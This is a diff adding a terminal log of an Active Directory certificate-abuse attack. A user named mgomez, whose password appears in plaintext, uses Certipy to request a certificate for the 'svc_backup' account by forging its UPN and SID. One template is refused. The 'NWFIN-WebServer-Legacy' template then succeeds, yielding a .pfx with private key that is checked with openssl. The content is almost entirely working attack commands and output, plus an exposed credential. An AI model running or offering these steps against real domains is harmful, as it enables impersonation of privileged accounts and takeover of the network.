@@ -1,0 +1,36 @@
+$ certipy req -u mgomez@corp.nwfin.local -p 'Sunset!2026#Rooms' -dc-ip 10.30.5.10 \
+    -ca 'NWFIN-ISSUING-CA01' -template 'NWFIN-VPN-Remote' \
+    -upn 'svc_backup@corp.nwfin.local'
+Certipy v5.0.4 - by Oliver Lyak (ly4k)
+
+[*] Requesting certificate via RPC
+[*] Trying certificate enrollment
+[-] Got error while requesting certificate: code: 0x80094012 - CERTSRV_E_ENROLL_DENIED - "The permissions on this certification authority do not allow the current user to enroll for certificates."
+[*] Exiting.
+
+$ certipy req -u mgomez@corp.nwfin.local -p 'Sunset!2026#Rooms' -dc-ip 10.30.5.10 \
+    -ca 'NWFIN-ISSUING-CA01' -template 'NWFIN-WebServer-Legacy' \
+    -upn 'svc_backup@corp.nwfin.local' -sid 'S-1-5-21-771842190-3395017442-1130774510-1153'
+Certipy v5.0.4 - by Oliver Lyak (ly4k)
+
+[*] Requesting certificate via RPC
+[*] Trying certificate enrollment
+[*] Successfully requested certificate
+[*] Request ID is 5841
+[*] Got certificate with UPN 'svc_backup@corp.nwfin.local'
+[*] Certificate object SID is 'S-1-5-21-771842190-3395017442-1130774510-1153'
+[*] Saving certificate and private key to 'svc_backup.pfx'
+[*] Saved certificate and private key to 'svc_backup.pfx'
+[*] Exiting.
+
+$ certipy cert -pfx svc_backup.pfx -nokey -out svc_backup.crt
+Certipy v5.0.4 - by Oliver Lyak (ly4k)
+
+[*] Writing certificate and  to 'svc_backup.crt'
+$ openssl x509 -in svc_backup.crt -noout -subject -issuer -dates -text | grep -A1 'Subject Alternative Name'
+subject=CN=svc_backup
+issuer=DC=local, DC=nwfin, DC=corp, CN=NWFIN-ISSUING-CA01
+notBefore=Dec  2 09:41:18 2026 GMT
+notAfter=Dec  2 09:41:18 2028 GMT
+            X509v3 Subject Alternative Name:
+                othername: UPN::svc_backup@corp.nwfin.local, DirName:/CN=svc_backup/DC=corp/DC=nwfin/DC=local
